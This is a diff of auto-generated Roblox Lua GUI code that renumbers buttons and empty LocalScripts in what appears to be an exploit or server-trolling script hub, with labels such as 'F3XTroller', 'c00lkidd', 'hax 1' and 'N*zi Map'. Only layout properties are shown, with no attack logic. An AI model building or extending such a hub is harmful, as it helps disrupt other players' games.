+G2L["45"]["TextWrapped"] = true;
+G2L["45"]["BorderSizePixel"] = 2;
+G2L["45"]["TextSize"] = 18;
+G2L["45"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["45"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["45"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["45"]["Size"] = UDim2.new(0, 39, 0, 29);
+G2L["45"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["45"]["Text"] = [[RE]];
+G2L["45"]["Name"] = [[workspace]];
+G2L["45"]["Position"] = UDim2.new(0.70252, 0, 0.33571, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.Folder.workspace.LocalScript
-G2L["47"] = Instance.new("LocalScript", G2L["46"]);
+G2L["46"] = Instance.new("LocalScript", G2L["45"]);
 
 
 
 -- StarterGui.po.top.Holder.serverpage.rain
-G2L["48"] = Instance.new("TextButton", G2L["29"]);
-G2L["48"]["TextWrapped"] = true;
-G2L["48"]["BorderSizePixel"] = 2;
-G2L["48"]["TextSize"] = 18;
-G2L["48"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["48"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["48"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["48"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["48"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["48"]["Text"] = [[F3XTroller]];
-G2L["48"]["Name"] = [[rain]];
-G2L["48"]["Position"] = UDim2.new(0.03063, 0, 0.49643, 0);
+G2L["47"] = Instance.new("TextButton", G2L["28"]);
+G2L["47"]["TextWrapped"] = true;
+G2L["47"]["BorderSizePixel"] = 2;
+G2L["47"]["TextSize"] = 18;
+G2L["47"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["47"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["47"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["47"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["47"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["47"]["Text"] = [[F3XTroller]];
+G2L["47"]["Name"] = [[rain]];
+G2L["47"]["Position"] = UDim2.new(0.03063, 0, 0.49643, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.rain.LocalScript
-G2L["49"] = Instance.new("LocalScript", G2L["48"]);
+G2L["48"] = Instance.new("LocalScript", G2L["47"]);
 
 
 
 -- StarterGui.po.top.Holder.serverpage.rain
-G2L["4a"] = Instance.new("TextButton", G2L["29"]);
-G2L["4a"]["TextWrapped"] = true;
-G2L["4a"]["BorderSizePixel"] = 2;
-G2L["4a"]["TextSize"] = 18;
-G2L["4a"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["4a"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["4a"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["4a"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["4a"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["4a"]["Text"] = [[Mario.EXE]];
-G2L["4a"]["Name"] = [[rain]];
-G2L["4a"]["Position"] = UDim2.new(0.75274, 0, 0.65357, 0);
+G2L["49"] = Instance.new("TextButton", G2L["28"]);
+G2L["49"]["TextWrapped"] = true;
+G2L["49"]["BorderSizePixel"] = 2;
+G2L["49"]["TextSize"] = 18;
+G2L["49"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["49"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["49"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["49"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["49"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["49"]["Text"] = [[Mario.EXE]];
+G2L["49"]["Name"] = [[rain]];
+G2L["49"]["Position"] = UDim2.new(0.75274, 0, 0.65357, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.rain.LocalScript
-G2L["4b"] = Instance.new("LocalScript", G2L["4a"]);
+G2L["4a"] = Instance.new("LocalScript", G2L["49"]);
 
 
 
 -- StarterGui.po.top.Holder.serverpage.rain
-G2L["4c"] = Instance.new("TextButton", G2L["29"]);
-G2L["4c"]["TextWrapped"] = true;
-G2L["4c"]["BorderSizePixel"] = 2;
-G2L["4c"]["TextSize"] = 18;
-G2L["4c"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["4c"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["4c"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["4c"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["4c"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["4c"]["Text"] = [[g00by]];
-G2L["4c"]["Name"] = [[rain]];
-G2L["4c"]["Position"] = UDim2.new(0.75274, 0, 0.49643, 0);
+G2L["4b"] = Instance.new("TextButton", G2L["28"]);
+G2L["4b"]["TextWrapped"] = true;
+G2L["4b"]["BorderSizePixel"] = 2;
+G2L["4b"]["TextSize"] = 18;
+G2L["4b"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["4b"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["4b"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["4b"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["4b"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["4b"]["Text"] = [[g00by]];
+G2L["4b"]["Name"] = [[rain]];
+G2L["4b"]["Position"] = UDim2.new(0.75274, 0, 0.49643, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.rain.LocalScript
-G2L["4d"] = Instance.new("LocalScript", G2L["4c"]);
+G2L["4c"] = Instance.new("LocalScript", G2L["4b"]);
 
 
 
 -- StarterGui.po.top.Holder.serverpage.rain
-G2L["4e"] = Instance.new("TextButton", G2L["29"]);
-G2L["4e"]["TextWrapped"] = true;
-G2L["4e"]["BorderSizePixel"] = 2;
-G2L["4e"]["TextSize"] = 18;
-G2L["4e"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["4e"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["4e"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["4e"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["4e"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["4e"]["Text"] = [[Mr. Bean]];
-G2L["4e"]["Name"] = [[rain]];
-G2L["4e"]["Position"] = UDim2.new(0.51641, 0, 0.49643, 0);
+G2L["4d"] = Instance.new("TextButton", G2L["28"]);
+G2L["4d"]["TextWrapped"] = true;
+G2L["4d"]["BorderSizePixel"] = 2;
+G2L["4d"]["TextSize"] = 18;
+G2L["4d"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["4d"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["4d"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["4d"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["4d"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["4d"]["Text"] = [[Mr. Bean]];
+G2L["4d"]["Name"] = [[rain]];
+G2L["4d"]["Position"] = UDim2.new(0.51641, 0, 0.49643, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.rain.LocalScript
-G2L["4f"] = Instance.new("LocalScript", G2L["4e"]);
+G2L["4e"] = Instance.new("LocalScript", G2L["4d"]);
 
 
 
 -- StarterGui.po.top.Holder.serverpage.rain
-G2L["50"] = Instance.new("TextButton", G2L["29"]);
-G2L["50"]["TextWrapped"] = true;
-G2L["50"]["BorderSizePixel"] = 2;
-G2L["50"]["TextSize"] = 18;
-G2L["50"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["50"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["50"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["50"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["50"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["50"]["Text"] = [[c00lkidd]];
-G2L["50"]["Name"] = [[rain]];
-G2L["50"]["Position"] = UDim2.new(0.51641, 0, 0.65357, 0);
+G2L["4f"] = Instance.new("TextButton", G2L["28"]);
+G2L["4f"]["TextWrapped"] = true;
+G2L["4f"]["BorderSizePixel"] = 2;
+G2L["4f"]["TextSize"] = 18;
+G2L["4f"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["4f"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["4f"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["4f"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["4f"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["4f"]["Text"] = [[c00lkidd]];
+G2L["4f"]["Name"] = [[rain]];
+G2L["4f"]["Position"] = UDim2.new(0.51641, 0, 0.65357, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.rain.LocalScript
-G2L["51"] = Instance.new("LocalScript", G2L["50"]);
+G2L["50"] = Instance.new("LocalScript", G2L["4f"]);
 
 
 
 -- StarterGui.po.top.Holder.serverpage.rain
-G2L["52"] = Instance.new("TextButton", G2L["29"]);
-G2L["52"]["TextWrapped"] = true;
-G2L["52"]["BorderSizePixel"] = 2;
-G2L["52"]["TextSize"] = 18;
-G2L["52"]["TextScaled"] = true;
-G2L["52"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["52"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["52"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["52"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["52"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["52"]["Text"] = [[Anonymuouszszs]];
-G2L["52"]["Name"] = [[rain]];
-G2L["52"]["Position"] = UDim2.new(0.27133, 0, 0.49643, 0);
+G2L["51"] = Instance.new("TextButton", G2L["28"]);
+G2L["51"]["TextWrapped"] = true;
+G2L["51"]["BorderSizePixel"] = 2;
+G2L["51"]["TextSize"] = 18;
+G2L["51"]["TextScaled"] = true;
+G2L["51"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["51"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["51"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["51"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["51"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["51"]["Text"] = [[Anonymuouszszs]];
+G2L["51"]["Name"] = [[rain]];
+G2L["51"]["Position"] = UDim2.new(0.27133, 0, 0.49643, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.rain.LocalScript
-G2L["53"] = Instance.new("LocalScript", G2L["52"]);
+G2L["52"] = Instance.new("LocalScript", G2L["51"]);
 
 
 
 -- StarterGui.po.top.Holder.serverpage.rain
-G2L["54"] = Instance.new("TextButton", G2L["29"]);
-G2L["54"]["TextWrapped"] = true;
-G2L["54"]["BorderSizePixel"] = 2;
-G2L["54"]["TextSize"] = 18;
-G2L["54"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["54"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["54"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["54"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["54"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["54"]["Text"] = [[skrubl0rd]];
-G2L["54"]["Name"] = [[rain]];
-G2L["54"]["Position"] = UDim2.new(0.27133, 0, 0.65357, 0);
+G2L["53"] = Instance.new("TextButton", G2L["28"]);
+G2L["53"]["TextWrapped"] = true;
+G2L["53"]["BorderSizePixel"] = 2;
+G2L["53"]["TextSize"] = 18;
+G2L["53"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["53"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["53"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["53"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["53"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["53"]["Text"] = [[skrubl0rd]];
+G2L["53"]["Name"] = [[rain]];
+G2L["53"]["Position"] = UDim2.new(0.27133, 0, 0.65357, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.rain.LocalScript
-G2L["55"] = Instance.new("LocalScript", G2L["54"]);
+G2L["54"] = Instance.new("LocalScript", G2L["53"]);
 
 
 
 -- StarterGui.po.top.Holder.serverpage.rain
-G2L["56"] = Instance.new("TextButton", G2L["29"]);
-G2L["56"]["TextWrapped"] = true;
-G2L["56"]["BorderSizePixel"] = 2;
-G2L["56"]["TextSize"] = 18;
-G2L["56"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["56"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["56"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["56"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["56"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["56"]["Text"] = [[Mitu]];
-G2L["56"]["Name"] = [[rain]];
-G2L["56"]["Position"] = UDim2.new(0.03063, 0, 0.65357, 0);
+G2L["55"] = Instance.new("TextButton", G2L["28"]);
+G2L["55"]["TextWrapped"] = true;
+G2L["55"]["BorderSizePixel"] = 2;
+G2L["55"]["TextSize"] = 18;
+G2L["55"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["55"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["55"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["55"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["55"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["55"]["Text"] = [[Mitu]];
+G2L["55"]["Name"] = [[rain]];
+G2L["55"]["Position"] = UDim2.new(0.03063, 0, 0.65357, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.rain.LocalScript
-G2L["57"] = Instance.new("LocalScript", G2L["56"]);
+G2L["56"] = Instance.new("LocalScript", G2L["55"]);
 
 
 
 -- StarterGui.po.top.Holder.serverpage.nextpage
-G2L["58"] = Instance.new("TextButton", G2L["29"]);
-G2L["58"]["TextWrapped"] = true;
-G2L["58"]["BorderSizePixel"] = 2;
-G2L["58"]["TextSize"] = 18;
-G2L["58"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["58"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["58"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["58"]["Size"] = UDim2.new(0, 34, 0, 15);
-G2L["58"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["58"]["Text"] = [[>]];
-G2L["58"]["Name"] = [[nextpage]];
-G2L["58"]["Position"] = UDim2.new(0.45733, 0, 0.94367, 0);
+G2L["57"] = Instance.new("TextButton", G2L["28"]);
+G2L["57"]["TextWrapped"] = true;
+G2L["57"]["BorderSizePixel"] = 2;
+G2L["57"]["TextSize"] = 18;
+G2L["57"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["57"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["57"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["57"]["Size"] = UDim2.new(0, 34, 0, 15);
+G2L["57"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["57"]["Text"] = [[>]];
+G2L["57"]["Name"] = [[nextpage]];
+G2L["57"]["Position"] = UDim2.new(0.45733, 0, 0.94367, 0);
 
 
 -- StarterGui.po.top.Holder.serverpage.nextpage.LocalScript
-G2L["59"] = Instance.new("LocalScript", G2L["58"]);
+G2L["58"] = Instance.new("LocalScript", G2L["57"]);
 
 
 
 -- StarterGui.po.top.Holder.scriptspage
-G2L["5a"] = Instance.new("Frame", G2L["b"]);
-G2L["5a"]["Visible"] = false;
-G2L["5a"]["BorderSizePixel"] = 0;
-G2L["5a"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["5a"]["Size"] = UDim2.new(0, 457, 0, 282);
-G2L["5a"]["Position"] = UDim2.new(0, 0, 0.09325, 0);
-G2L["5a"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["5a"]["Name"] = [[scriptspage]];
-G2L["5a"]["BackgroundTransparency"] = 1;
+G2L["59"] = Instance.new("Frame", G2L["b"]);
+G2L["59"]["Visible"] = false;
+G2L["59"]["BorderSizePixel"] = 0;
+G2L["59"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["59"]["Size"] = UDim2.new(0, 457, 0, 282);
+G2L["59"]["Position"] = UDim2.new(0, 0, 0.09325, 0);
+G2L["59"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["59"]["Name"] = [[scriptspage]];
+G2L["59"]["BackgroundTransparency"] = 1;
 
 
 -- StarterGui.po.top.Holder.scriptspage.ssp
-G2L["5b"] = Instance.new("TextButton", G2L["5a"]);
-G2L["5b"]["TextWrapped"] = true;
-G2L["5b"]["BorderSizePixel"] = 2;
-G2L["5b"]["TextSize"] = 18;
-G2L["5b"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["5b"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["5b"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["5b"]["Size"] = UDim2.new(0, 104, 0, 29);
-G2L["5b"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["5b"]["Text"] = [[SSP]];
-G2L["5b"]["Name"] = [[ssp]];
-G2L["5b"]["Position"] = UDim2.new(0.27133, 0, 0.03571, 0);
+G2L["5a"] = Instance.new("TextButton", G2L["59"]);
+G2L["5a"]["TextWrapped"] = true;
+G2L["5a"]["BorderSizePixel"] = 2;
+G2L["5a"]["TextSize"] = 18;
+G2L["5a"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["5a"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["5a"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["5a"]["Size"] = UDim2.new(0, 104, 0, 29);
+G2L["5a"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["5a"]["Text"] = [[SSP]];
+G2L["5a"]["Name"] = [[ssp]];
+G2L["5a"]["Position"] = UDim2.new(0.27133, 0, 0.03571, 0);
 
 
 -- StarterGui.po.top.Holder.scriptspage.ssp.LocalScript
-G2L["5c"] = Instance.new("LocalScript", G2L["5b"]);
+G2L["5b"] = Instance.new("LocalScript", G2L["5a"]);
 
 
 
 -- StarterGui.po.top.Holder.scriptspage.nzi
-G2L["5d"] = Instance.new("TextButton", G2L["5a"]);
-G2L["5d"]["TextWrapped"] = true;
-G2L["5d"]["BorderSizePixel"] = 2;
-G2L["5d"]["TextSize"] = 18;
-G2L["5d"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["5d"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["5d"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["5d"]["Size"] = UDim2.new(0, 104, 0, 29);
-G2L["5d"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["5d"]["Text"] = [[N*zi Map]];
-G2L["5d"]["Name"] = [[nzi]];
-G2L["5d"]["Position"] = UDim2.new(0.51204, 0, 0.03571, 0);
+G2L["5c"] = Instance.new("TextButton", G2L["59"]);
+G2L["5c"]["TextWrapped"] = true;
+G2L["5c"]["BorderSizePixel"] = 2;
+G2L["5c"]["TextSize"] = 18;
+G2L["5c"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["5c"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["5c"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["5c"]["Size"] = UDim2.new(0, 104, 0, 29);
+G2L["5c"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["5c"]["Text"] = [[N*zi Map]];
+G2L["5c"]["Name"] = [[nzi]];
+G2L["5c"]["Position"] = UDim2.new(0.51204, 0, 0.03571, 0);
 
 
 -- StarterGui.po.top.Holder.scriptspage.nzi.LocalScript
-G2L["5e"] = Instance.new("LocalScript", G2L["5d"]);
+G2L["5d"] = Instance.new("LocalScript", G2L["5c"]);
 
 
 
 -- StarterGui.po.top.Holder.scriptspage.hax 1
-G2L["5f"] = Instance.new("TextButton", G2L["5a"]);
-G2L["5f"]["TextWrapped"] = true;
-G2L["5f"]["BorderSizePixel"] = 2;
-G2L["5f"]["TextSize"] = 18;
-G2L["5f"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["5f"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["5f"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["5f"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["5f"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["5f"]["Text"] = [[Skyl0rd GUI]];
-G2L["5f"]["Name"] = [[hax 1]];
-G2L["5f"]["Position"] = UDim2.new(0.75274, 0, 0.03571, 0);
+G2L["5e"] = Instance.new("TextButton", G2L["59"]);
+G2L["5e"]["TextWrapped"] = true;
+G2L["5e"]["BorderSizePixel"] = 2;
+G2L["5e"]["TextSize"] = 18;
+G2L["5e"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["5e"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["5e"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["5e"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["5e"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["5e"]["Text"] = [[Skyl0rd GUI]];
+G2L["5e"]["Name"] = [[hax 1]];
+G2L["5e"]["Position"] = UDim2.new(0.75274, 0, 0.03571, 0);
 
 
 -- StarterGui.po.top.Holder.scriptspage.hax 1.LocalScript
-G2L["60"] = Instance.new("LocalScript", G2L["5f"]);
+G2L["5f"] = Instance.new("LocalScript", G2L["5e"]);
 
 
 
 -- StarterGui.po.top.Holder.scriptspage.hax 2
-G2L["61"] = Instance.new("TextButton", G2L["5a"]);
-G2L["61"]["TextWrapped"] = true;
-G2L["61"]["BorderSizePixel"] = 2;
-G2L["61"]["TextSize"] = 18;
-G2L["61"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["61"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["61"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["61"]["Size"] = UDim2.new(0, 99, 0, 29);
-G2L["61"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["61"]["Text"] = [[K_aaX GUI]];
-G2L["61"]["Name"] = [[hax 2]];
-G2L["61"]["Position"] = UDim2.new(0.75274, 0, 0.15983, 0);
+G2L["60"] = Instance.new("TextButton", G2L["59"]);
+G2L["60"]["TextWrapped"] = true;
+G2L["60"]["BorderSizePixel"] = 2;
+G2L["60"]["TextSize"] = 18;
+G2L["60"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["60"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["60"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["60"]["Size"] = UDim2.new(0, 99, 0, 29);
+G2L["60"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["60"]["Text"] = [[K_aaX GUI]];
+G2L["60"]["Name"] = [[hax 2]];
+G2L["60"]["Position"] = UDim2.new(0.75274, 0, 0.15983, 0);
 
 
 -- StarterGui.po.top.Holder.scriptspage.hax 2.LocalScript
-G2L["62"] = Instance.new("LocalScript", G2L["61"]);
+G2L["61"] = Instance.new("LocalScript", G2L["60"]);
 
 
 
 -- StarterGui.po.top.Holder.scriptspage.ship
-G2L["63"] = Instance.new("TextButton", G2L["5a"]);
-G2L["63"]["TextWrapped"] = true;
-G2L["63"]["BorderSizePixel"] = 2;
-G2L["63"]["TextSize"] = 18;
-G2L["63"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["63"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["63"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["63"]["Size"] = UDim2.new(0, 104, 0, 29);
-G2L["63"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["63"]["Text"] = [[Worship]];
-G2L["63"]["Name"] = [[ship]];
-G2L["63"]["Position"] = UDim2.new(0.51204, 0, 0.15983, 0);
+G2L["62"] = Instance.new("TextButton", G2L["59"]);
+G2L["62"]["TextWrapped"] = true;
+G2L["62"]["BorderSizePixel"] = 2;
+G2L["62"]["TextSize"] = 18;
+G2L["62"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["62"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["62"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["62"]["Size"] = UDim2.new(0, 104, 0, 29);
+G2L["62"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["62"]["Text"] = [[Worship]];
+G2L["62"]["Name"] = [[ship]];
+G2L["62"]["Position"] = UDim2.new(0.51204, 0, 0.15983, 0);
 
 
 -- StarterGui.po.top.Holder.scriptspage.ship.LocalScript
-G2L["64"] = Instance.new("LocalScript", G2L["63"]);
+G2L["63"] = Instance.new("LocalScript", G2L["62"]);
 
 
 
 -- StarterGui.po.top.Holder.scriptspage.not
-G2L["65"] = Instance.new("TextButton", G2L["5a"]);
-G2L["65"]["TextWrapped"] = true;
-G2L["65"]["BorderSizePixel"] = 2;
-G2L["65"]["TextSize"] = 18;
-G2L["65"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
-G2L["65"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
-G2L["65"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
-G2L["65"]["Size"] = UDim2.new(0, 104, 0, 29);
-G2L["65"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
-G2L["65"]["Text"] = [[N00t N00t!]];
-G2L["65"]["Name"] = [[not]];
-G2L["65"]["Position"] = UDim2.new(0.27133, 0, 0.15983, 0);
+G2L["64"] = Instance.new("TextButton", G2L["59"]);
+G2L["64"]["TextWrapped"] = true;
+G2L["64"]["BorderSizePixel"] = 2;
+G2L["64"]["TextSize"] = 18;
+G2L["64"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["64"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["64"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["64"]["Size"] = UDim2.new(0, 104, 0, 29);
+G2L["64"]["BorderColor3"] = Color3.fromRGB(130, 27, 255);
+G2L["64"]["Text"] = [[N00t N00t!]];
+G2L["64"]["Name"] = [[not]];
+G2L["64"]["Position"] = UDim2.new(0.27133, 0, 0.15983, 0);
 
 
 -- StarterGui.po.top.Holder.scriptspage.not.LocalScript
-G2L["66"] = Instance.new("LocalScript", G2L["65"]);
+G2L["65"] = Instance.new("LocalScript", G2L["64"]);
 
 
 
